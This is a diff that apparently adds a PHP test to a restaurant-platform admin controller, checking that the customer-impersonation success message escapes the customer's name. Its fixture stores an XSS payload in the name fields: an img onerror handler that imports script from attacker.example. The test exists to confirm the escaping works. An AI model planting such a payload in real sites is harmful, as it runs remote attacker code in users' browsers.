@@ -258,6 +258,23 @@ it('impersonates customer successfully', function(): void {
         ->message->toBe(sprintf(lang('igniter.user::default.customers.alert_impersonate_success'), 'John Doe'));
 });
 
+it('escapes the customer name in the impersonation message', function(): void {
+    $customer = Customer::factory()->create([
+        'first_name' => '<img src=x onerror="',
+        'last_name' => "import('//attacker.example/a')\">",
+    ]);
+    $authGate = Mockery::mock(Gate::class);
+    $authGate->shouldReceive('inspect')->with('Admin.ImpersonateCustomers')->andReturnSelf();
+    $authGate->shouldReceive('allowed')->andReturnTrue();
+    app()->instance(Gate::class, $authGate);
+
+    (new Customers)->onImpersonate('edit', $customer->getKey());
+
+    expect(flash()->messages()->first()->message)
+        ->not->toContain('<img')
+        ->toContain('&lt;img src=x onerror=');
+});
+
 it('throws exception when unauthorized to impersonate customer', function(): void {
     $customer = Customer::factory()->create([
         'first_name' => 'John',
